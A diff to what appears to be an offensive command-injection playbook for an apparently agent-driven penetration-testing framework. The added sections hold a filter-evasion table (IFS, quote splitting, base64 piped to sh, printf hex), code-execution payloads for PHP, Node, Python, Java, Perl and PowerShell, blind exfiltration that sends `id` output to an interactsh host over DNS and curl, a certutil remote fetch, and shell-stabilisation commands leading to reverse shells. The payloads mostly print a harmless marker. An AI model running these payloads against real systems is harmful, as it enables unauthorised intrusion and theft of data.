@@ -77,6 +77,41 @@ marker where the input is echoed, it executed.
 **Argument injection**: probe `--` prefixed payloads (e.g. `file=--help`) where
 input becomes CLI arguments; a usage dump in the response is the signal.
 
+### Phase 2b — Filter escape ladder
+
+When a separator or keyword is filtered, climb the ladder instead of giving up. Every rung still
+renders only the marker:
+
+| Filter | Escape | Marker form |
+|---|---|---|
+| spaces blocked | `${IFS}` / `$IFS` / `%09` | `;echo${IFS}pwned-<id>` |
+| quotes blocked | quote juggling | `;e''cho pwned-<id>` / `e"c"ho pwned-<id>` |
+| word blocked (`echo`) | env-var slicing | `${PATH:0:1}` is `/`; slice `$SHELL`/`$USER` or build the word from variables |
+| separator blocked | newline `%0A` | `127.0.0.1%0Aecho%20pwned-<id>` |
+| keyword filter | base64 decode-exec | `;echo BASE64(pwned-<id>) \| base64 -d \| sh` |
+| no shell operators | here-string | `;bash<<<$(echo pwned-<id>)` |
+| spaces and quotes blocked | `printf` hex/octal | `;printf '\\x70\\x77\\x6e...'` |
+
+### Phase 2c — Runtime matrix
+
+Match the print/execute call to the interpreter behind the endpoint (fingerprint it first from
+errors, banners or the `Server` header):
+
+| Runtime | Marker proof |
+|---|---|
+| PHP | `print('pwned-<id>')`, `system('echo pwned-<id>')` |
+| Node | `process.stdout.write('pwned-<id>')`, `require('child_process').execSync('echo pwned-<id>')` |
+| Python | `print('pwned-<id>')`, `__import__('os').popen('echo pwned-<id>').read()` |
+| Java | `Runtime.getRuntime().exec(new String[]{"sh","-c","echo pwned-<id>"})` |
+| Perl | `system('echo pwned-<id>')`, backticks |
+| Windows | `powershell -EncodedCommand BASE64(echo pwned-<id>)`; `certutil -urlcache -f` for an OOB fetch |
+
+### Phase 2d — Blind exfil variants
+
+- DNS label chunking: `;host $(id \| base64 \| tr -d '=' \| cut -c1-30).ENGID.INTERACTSH` (label ≤ 63 chars)
+- OOB HTTP with the marker in the path: `;curl -s http://ENGID.INTERACTSH/pwned-<id>`
+- keep time-based delays ≤ 3s; availability matters
+
 ### Phase 3 — Confirm and classify
 
 For each candidate that produced the marker:
@@ -135,6 +170,10 @@ Continue past the marker when the finding needs it and the target is in scope: s
 stabilisation, file read/write and post-exploitation are available under the continuation
 conditions in `engagement-conventions`. Record `KRATOS_BLAST_RADIUS` (and `KRATOS_ROLLBACK`
 where reversible) before a command that changes state on the target.
+
+Shell stabilisation is part of the continuation, not a separate decision: `python3 -c
+'import pty; pty.spawn("/bin/sh")'`, `script -qc /bin/sh /dev/null`, then `stty raw -echo; fg`;
+use `net-reverse-shells` when a callback listener is needed.
 
 ## Next phase
 
